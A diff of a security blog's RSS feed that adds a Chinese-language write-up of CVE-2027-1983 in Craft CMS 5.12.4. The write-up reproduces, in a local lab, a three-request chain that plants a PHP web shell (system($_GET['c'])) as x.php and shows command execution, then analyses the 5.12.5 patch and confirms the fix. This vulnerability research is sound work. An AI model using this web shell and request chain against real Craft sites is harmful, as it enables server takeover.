@@ -5,14 +5,9 @@
         <link>https://blog.wxl.pw</link>
         <description>娃娃团队官方博客（娃娃團隊官方部落格）：聚焦資安研究、CVE 漏洞分析、二進位逆向、Linux 與 Node.js 核心底層技術、AI 工具與工程實踐，支援繁簡體中文閱讀。</description>
         <language>zh-CN</language>
-        <pubDate>Fri, 01 Jan 2027 23:10:46 +0000</pubDate>
-        <lastBuildDate>Fri, 01 Jan 2027 23:10:46 +0000</lastBuildDate>
+        <pubDate>Sat, 02 Jan 2027 00:03:27 +0000</pubDate>
+        <lastBuildDate>Sat, 02 Jan 2027 00:03:27 +0000</lastBuildDate>
         <category>重置</category>
-        <category>CVE-2026-159651</category>
-        <category>anacron</category>
-        <category>供应链后门</category>
-        <category>漏洞复现</category>
-        <category>恶意代码分析</category>
         <category>Adminer</category>
         <category>PostgreSQL</category>
         <category>PDO</category>
@@ -20,6 +15,11 @@
         <category>OpenSSL</category>
         <category>NUL byte</category>
         <category>RCE</category>
+        <category>漏洞复现</category>
+        <category>CVE-2026-159651</category>
+        <category>anacron</category>
+        <category>供应链后门</category>
+        <category>恶意代码分析</category>
         <category>漏洞分析</category>
         <category>CVE-2026-133554</category>
         <category>Ash</category>
@@ -30,13 +30,13 @@
         <category>BLKSECDISCARD</category>
         <category>页缓存</category>
         <category>块设备</category>
-        <category>Cacti</category>
-        <category>nginx</category>
-        <category>PHP-FPM</category>
         <category>CVE-2026-159595</category>
         <category>BlueZ</category>
         <category>SDP</category>
         <category>堆越界</category>
+        <category>Cacti</category>
+        <category>nginx</category>
+        <category>PHP-FPM</category>
         <category>CVE-2026-160227</category>
         <category>CodeFever</category>
         <category>TOTP</category>
@@ -44,6 +44,9 @@
         <category>CVE-2026-157840</category>
         <category>TCP/IP</category>
         <category>IPv6</category>
+        <category>CVE-2027-1983</category>
+        <category>Craft CMS</category>
+        <category>文件上传</category>
         <category>CVE-2026-161349</category>
         <category>Cua</category>
         <category>OCI</category>
@@ -83,13 +86,13 @@
         <category>OCSP</category>
         <category>堆溢出</category>
         <category>ASan</category>
+        <category>CVE-2026-159625</category>
+        <category>Kamailio</category>
+        <category>SIP</category>
         <category>TLS指纹</category>
         <category>JA4</category>
         <category>JA3</category>
         <category>指纹识别</category>
-        <category>CVE-2026-159625</category>
-        <category>Kamailio</category>
-        <category>SIP</category>
         <category>CVE-2026-162296</category>
         <category>kamal-proxy</category>
         <category>反向代理</category>
@@ -129,11 +132,11 @@
         <category>base64</category>
         <category>KMC</category>
         <category>整数截断</category>
-        <category>NetBird</category>
-        <category>Linux</category>
         <category>CVE-2026-142748</category>
         <category>IIS</category>
         <category>ASP.NET</category>
+        <category>NetBird</category>
+        <category>Linux</category>
         <category>TLS 1.3</category>
         <category>CVE-2026-141128</category>
         <category>事件驱动</category>
@@ -152,7 +155,6 @@
         <category>CVE-2026-162566</category>
         <category>LDAP</category>
         <category>PHP</category>
-        <category>文件上传</category>
         <category>CVE-2026-107495</category>
         <category>CVE-2026-72896</category>
         <category>OpenWrt</category>
@@ -215,6 +217,73 @@
         <category>网络</category>
         <category>重装</category>
         <category>线路</category>
+        <item>
+            <guid isPermalink="true">https://blog.wxl.pw/2027/01/02/craft-cms-5124-filename-replace-file-xphp-rce/</guid>
+            <title>为什么 Craft CMS 5.12.4 的 filename 参数能把上传的 json 写成 x.php 执行（CVE-2027-1983）</title>
+            <link>https://blog.wxl.pw/2027/01/02/craft-cms-5124-filename-replace-file-xphp-rce/</link>
+            <category>RCE</category>
+            <category>漏洞复现</category>
+            <category>CVE-2027-1983</category>
+            <category>Craft CMS</category>
+            <category>文件上传</category>
+            <pubDate>Sat, 02 Jan 2027 00:03:27 +0000</pubDate>
+            <description><![CDATA[ &lt;h2 id=&#34;5125-改了两处&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#5125-改了两处&#34;&gt;#&lt;/a&gt; 5.12.5 改了两处&lt;/h2&gt;
+&lt;p&gt;12 月 30 日，Craft CMS 发布 GHSA-9p3q-pccj-957r（CVE-2027-1983）。公告写得很克制： &lt;code&gt;/actions/elements/save&lt;/code&gt;  和行内编辑能通过请求参数改资产的  &lt;code&gt;filename&lt;/code&gt; ，这条路绕过  &lt;code&gt;newFilename&lt;/code&gt;  要走的扩展名校验，磁盘上的文件仍留在原位； &lt;code&gt;/actions/assets/replace-file&lt;/code&gt;  在同时传  &lt;code&gt;assetId&lt;/code&gt;  和  &lt;code&gt;sourceAssetId&lt;/code&gt;  时，会把源资产的文件内容拷到目标资产当前的文件名下，名字没有变，扩展名也就没人查。两件事接在一起，一个有资产权限的账号就能把装着服务端代码的文件写成  &lt;code&gt;x.php&lt;/code&gt; 。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;p&gt;修复只有一个 commit，614c797a。第一处在  &lt;code&gt;src/elements/Asset.php&lt;/code&gt; （1398 行）新增了一个重写：&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;public&lt;/span&gt; &lt;span class=&#34;function&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;function&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;setAttributesFromRequest&lt;/span&gt;(&lt;span class=&#34;params&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;array&lt;/span&gt; $values&lt;/span&gt;): &lt;span class=&#34;title&#34;&gt;void&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;function&#34;&gt;&lt;/span&gt;&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;comment&#34;&gt;// The filename can only be changed via `newFilename` or `newLocation`, which validate it and move the file&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;unset&lt;/span&gt;($values[&lt;span class=&#34;string&#34;&gt;&amp;#x27;filename&amp;#x27;&lt;/span&gt;]);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;built_in&#34;&gt;parent&lt;/span&gt;::setAttributesFromRequest($values);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;第二处在  &lt;code&gt;src/services/Assets.php&lt;/code&gt;  的  &lt;code&gt;replaceAssetFile()&lt;/code&gt;  开头（183 到 190 行）：&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;// The filename may be the asset&amp;#x27;s current one, which won&amp;#x27;t get validated when saving&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$extension = strtolower(pathinfo($filename, PATHINFO_EXTENSION));&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (!in_array($extension, Craft::$app-&amp;gt;getConfig()-&amp;gt;getGeneral()-&amp;gt;allowedFileExtensions, &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;)) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;throw&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;new&lt;/span&gt; AssetDisallowedExtensionException(Craft::t(&lt;span class=&#34;string&#34;&gt;&amp;#x27;app&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;#x27;“&amp;#123;extension&amp;#125;” is not an allowed file extension.&amp;#x27;&lt;/span&gt;, [&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;string&#34;&gt;&amp;#x27;extension&amp;#x27;&lt;/span&gt; =&amp;gt; $extension,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    ]));&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;同一个 commit 还把  &lt;code&gt;Asset::canSave()&lt;/code&gt;  拆出  &lt;code&gt;canSaveInVolume()&lt;/code&gt;  和  &lt;code&gt;canSaveInFolder()&lt;/code&gt; ，换卷、换目录时也要求相应的  &lt;code&gt;saveAssets&lt;/code&gt;  权限。那是权限侧的加固，跟文件名无关，这条链用不上。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798845285736-0qxog-fig4_patch.png?v=1&#34; alt=&#34;图4 5.12.5 两处改动的位置&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;一个-5124-的靶场&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#一个-5124-的靶场&#34;&gt;#&lt;/a&gt; 一个 5.12.4 的靶场&lt;/h2&gt;
+&lt;p&gt;环境是 Debian 13，PHP 8.4（nginx + php-fpm），MariaDB 11.8。项目用  &lt;code&gt;composer create-project craftcms/craft&lt;/code&gt;  装下来，锁到 5.12.4 后跑  &lt;code&gt;php craft install/craft&lt;/code&gt; ；edition 设成 Pro（Solo 只允许一个用户）。新建一个本地卷 uploads，文件系统目录放在 web root 下，URL 走  &lt;code&gt;/uploads&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;低权账号给的是  &lt;code&gt;accessCp&lt;/code&gt;  加 uploads 卷的  &lt;code&gt;viewAssets&lt;/code&gt; 、 &lt;code&gt;saveAssets&lt;/code&gt; 、 &lt;code&gt;replaceFiles&lt;/code&gt; 。按公告，资产是别人上传的话还要 peer 版本的那几个权限；这次两个资产都是这个账号传的。全局  &lt;code&gt;allowedFileExtensions&lt;/code&gt;  保持默认，100 个后缀，里面有  &lt;code&gt;json&lt;/code&gt; 、 &lt;code&gt;csv&lt;/code&gt; 、 &lt;code&gt;js&lt;/code&gt; 、 &lt;code&gt;md&lt;/code&gt; 、 &lt;code&gt;txt&lt;/code&gt; ，没有  &lt;code&gt;php&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;公告点名的入口有  &lt;code&gt;elements/save&lt;/code&gt;  和  &lt;code&gt;element-indexes/save-elements&lt;/code&gt;  两个，实测走的是前者；后者在行内改完一批元素之后也是走  &lt;code&gt;setAttributesFromRequest()&lt;/code&gt;  落库，同一段代码同一个洞。&lt;/p&gt;
+&lt;p&gt;顺便记一下卷的配置。Craft 5 把卷和文件系统的定义放在 project config 里（ &lt;code&gt;volumes&lt;/code&gt;  表和  &lt;code&gt;fs&lt;/code&gt;  的 YAML 配置），本地卷的  &lt;code&gt;path&lt;/code&gt;  指向  &lt;code&gt;web/uploads&lt;/code&gt; ， &lt;code&gt;hasUrls&lt;/code&gt;  设 true，URL 就挂到  &lt;code&gt;/uploads&lt;/code&gt; 。这个目录里的 .php 会被 php-fpm 接走，整条链的落点靠的就是它。&lt;/p&gt;
+&lt;h2 id=&#34;第一步上传一个装着-php-的-json&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#第一步上传一个装着-php-的-json&#34;&gt;#&lt;/a&gt; 第一步，上传一个装着 PHP 的 json&lt;/h2&gt;
+&lt;p&gt;一开始想用图片：4x4 的 png 77 字节，尾部拼一段  &lt;code&gt;&amp;lt;?php echo &amp;quot;PWN:&amp;quot;; system($_GET[&#39;c&#39;]); ?&amp;gt;&lt;/code&gt; ，一共 135 字节。上传接口  &lt;code&gt;/admin/actions/assets/upload&lt;/code&gt;  返回 200，磁盘上却只剩 100 字节，尾部的 PHP 段不见了。&lt;/p&gt;
+&lt;p&gt;问题在  &lt;code&gt;src/elements/Asset.php&lt;/code&gt;  第 3440 行。CP 上传的图片在保存前要过一遍  &lt;code&gt;Image::cleanImageByPath()&lt;/code&gt; ， &lt;code&gt;sanitizeCpImageUploads&lt;/code&gt;  默认是开的，重新编码会顺带丢掉文件尾部的追加数据。&lt;/p&gt;
+&lt;p&gt;把载体换成  &lt;code&gt;phpsrc.json&lt;/code&gt; ，58 字节的纯 PHP，同样走  &lt;code&gt;/admin/actions/assets/upload&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;POST /admin/actions/assets/upload   folderId=1   assets-upload=phpsrc.json&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;200  &amp;#123;&amp;quot;filename&amp;quot;:&amp;quot;phpsrc.json&amp;quot;,&amp;quot;assetId&amp;quot;:10,&amp;quot;url&amp;quot;:&amp;quot;http://127.0.0.1:8080/uploads/phpsrc.json&amp;quot;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;再传一张正常的  &lt;code&gt;shot.png&lt;/code&gt;  当目标（assetId 11）。现在手上有一份带代码的允许扩展名文件，和一个随便什么资产。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798844640626-q3cpx-fig1_chain.png?v=1&#34; alt=&#34;图1 三步链&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;第二步用-filename-参数改掉数据库里的名字&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#第二步用-filename-参数改掉数据库里的名字&#34;&gt;#&lt;/a&gt; 第二步，用 filename 参数改掉数据库里的名字&lt;/h2&gt;
+&lt;p&gt;请求  &lt;code&gt;elements/save&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;POST /admin/actions/elements/save&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;elementType=craft\elements\Asset&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;elementId=11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;filename=x.php&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;5.12.4 返回 200。响应里的  &lt;code&gt;element.filename&lt;/code&gt;  已经是  &lt;code&gt;x.php&lt;/code&gt; ， &lt;code&gt;kind&lt;/code&gt;  跟着变成  &lt;code&gt;php&lt;/code&gt; ， &lt;code&gt;locationError&lt;/code&gt;  是 null。回头看磁盘， &lt;code&gt;shot.png&lt;/code&gt;  还在原处，只是 11 号资产在数据库里叫  &lt;code&gt;x.php&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;同样两个资产，把参数换成  &lt;code&gt;newFilename=z.php&lt;/code&gt; ，结果完全不同：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;HTTP 400  locationError=&amp;quot;disallowed_extension&amp;quot;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;newLocation=&amp;quot;&amp;#123;folder:1&amp;#125;z.php&amp;quot;  filename=ctrl2.png&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;newFilename&lt;/code&gt;  会在  &lt;code&gt;Asset::beforeSave()&lt;/code&gt;  里先拼出  &lt;code&gt;newLocation&lt;/code&gt; ，再交给  &lt;code&gt;AssetLocationValidator&lt;/code&gt; ；校验器拿新名字的扩展名跟  &lt;code&gt;allowedFileExtensions&lt;/code&gt;  比对， &lt;code&gt;php&lt;/code&gt;  不在名单里，返回  &lt;code&gt;disallowed_extension&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;filename&lt;/code&gt;  走的是另一条路。 &lt;code&gt;setAttributesFromRequest()&lt;/code&gt;  把请求参数交给  &lt;code&gt;setAttributes()&lt;/code&gt; ， &lt;code&gt;Asset::setFilename(&#39;x.php&#39;)&lt;/code&gt;  写进  &lt;code&gt;_filename&lt;/code&gt; 。等  &lt;code&gt;beforeSave()&lt;/code&gt;  执行到这段：&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (!&lt;span class=&#34;keyword&#34;&gt;isset&lt;/span&gt;(&lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;_filename)) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (&lt;span class=&#34;keyword&#34;&gt;isset&lt;/span&gt;(&lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;newLocation)) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        [, &lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;filename] = Assets::parseFileLocation(&lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;newLocation);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#125; &lt;span class=&#34;keyword&#34;&gt;elseif&lt;/span&gt; (&lt;span class=&#34;keyword&#34;&gt;isset&lt;/span&gt;(&lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;newFilename)) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;filename = &lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;newFilename;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;keyword&#34;&gt;$this&lt;/span&gt;-&amp;gt;newFilename = &lt;span class=&#34;literal&#34;&gt;null&lt;/span&gt;;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;_filename&lt;/code&gt;  已经有值， &lt;code&gt;newFilename&lt;/code&gt;  /  &lt;code&gt;newLocation&lt;/code&gt;  整段被跳过， &lt;code&gt;newLocation&lt;/code&gt;  一直是空的，校验器没有入口。于是名字改了，文件没搬，扩展名也没查。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798845278441-j0rbg-fig2_two_paths.png?v=1&#34; alt=&#34;图2 newFilename 与 filename 的差别&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;第三步replace-file-把内容写进-xphp&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#第三步replace-file-把内容写进-xphp&#34;&gt;#&lt;/a&gt; 第三步，replace-file 把内容写进 x.php&lt;/h2&gt;
+&lt;p&gt;接下来是  &lt;code&gt;assets/replace-file&lt;/code&gt; ，参数只有两个 id：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;POST /admin/actions/assets/replace-file&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;assetId=11        (目标，数据库里的名字是 x.php)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;sourceAssetId=10  (内容源 phpsrc.json)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;返回 200：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&amp;quot;assetId&amp;quot;:&amp;quot;11&amp;quot;,&amp;quot;filename&amp;quot;:&amp;quot;x.php&amp;quot;,&amp;quot;formattedSize&amp;quot;:&amp;quot;58 B&amp;quot;,&amp;quot;formattedSizeInBytes&amp;quot;:&amp;quot;58 bytes&amp;quot;,&amp;quot;resultingUrl&amp;quot;:&amp;quot;http://127.0.0.1:8080/uploads/x.php&amp;quot;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;5.12.4 的  &lt;code&gt;actionReplaceFile()&lt;/code&gt;  在拿到  &lt;code&gt;assetId + sourceAssetId&lt;/code&gt;  时会调  &lt;code&gt;$assets-&amp;gt;replaceAssetFile($assetToReplace, $tempPath, $assetToReplace-&amp;gt;getFilename(), ...)&lt;/code&gt; 。第三个参数就是目标资产当前的名字  &lt;code&gt;x.php&lt;/code&gt; ； &lt;code&gt;replaceAssetFile()&lt;/code&gt;  收到名字后没有任何扩展名检查，设好  &lt;code&gt;tempFilePath&lt;/code&gt; 、 &lt;code&gt;newFilename&lt;/code&gt;  就  &lt;code&gt;saveElement()&lt;/code&gt; ，文件写到了  &lt;code&gt;uploads/x.php&lt;/code&gt; ，内容就是那 58 字节。&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl &lt;span class=&#34;string&#34;&gt;&amp;#x27;http://127.0.0.1:8080/uploads/x.php?c=id&amp;#x27;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;PWN:uid=33(www-data) gid=33(www-data) groups=33(www-data)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;php-fpm 跑这段代码，用户就是 web 服务器用户。从上传到执行，三个请求，账号权限只到  &lt;code&gt;viewAssets&lt;/code&gt;  /  &lt;code&gt;saveAssets&lt;/code&gt;  /  &lt;code&gt;replaceFiles&lt;/code&gt; 。&lt;/p&gt;
+&lt;h2 id=&#34;5125-上重放同一套请求&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#5125-上重放同一套请求&#34;&gt;#&lt;/a&gt; 5.12.5 上重放同一套请求&lt;/h2&gt;
+&lt;p&gt;另起一套 5.12.5 的 install（8081 端口），账号、卷、权限照旧：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;filename=x.php&lt;/code&gt;  返回 200，但  &lt;code&gt;element.filename&lt;/code&gt;  还是  &lt;code&gt;shot2.png&lt;/code&gt; ， &lt;code&gt;kind&lt;/code&gt;  是  &lt;code&gt;image&lt;/code&gt; ，参数被  &lt;code&gt;unset&lt;/code&gt;  掉了。&lt;/li&gt;
+&lt;li&gt;升级前就已经叫  &lt;code&gt;x.php&lt;/code&gt;  的存量资产（这里直接改库模拟），再拿来做  &lt;code&gt;replace-file&lt;/code&gt; ，5.12.5 在  &lt;code&gt;Assets.php&lt;/code&gt;  第 186 行抛异常： &lt;code&gt;500  &amp;#123;&amp;quot;name&amp;quot;:&amp;quot;Disallowed asset extension&amp;quot;,&amp;quot;message&amp;quot;:&amp;quot;“php” is not an allowed file extension.&amp;quot;,&amp;quot;exception&amp;quot;:&amp;quot;craft\\errors\\AssetDisallowedExtensionException&amp;quot;&amp;#125;&lt;/code&gt; 。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;这条扩展名检查用的是  &lt;code&gt;strtolower(pathinfo($filename, PATHINFO_EXTENSION))&lt;/code&gt; ，取的是末尾那个点后面的部分： &lt;code&gt;Test.PDF&lt;/code&gt;  会被归一成  &lt;code&gt;pdf&lt;/code&gt;  放过， &lt;code&gt;Test.txt.php&lt;/code&gt;  取到  &lt;code&gt;php&lt;/code&gt;  被拒； &lt;code&gt;allowedFileExtensions&lt;/code&gt;  读的是全局 general 配置，不是卷上一份单独的名单。公告的修法里还有一条给站长的临时建议：没法立刻升级的，先把不受信任账号的 “替换文件” 权限收掉。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798845282199-0au6d-fig3_compare.png?v=1&#34; alt=&#34;图3 5.12.4 与 5.12.5 的响应对比&#34; /&gt;&lt;/p&gt;
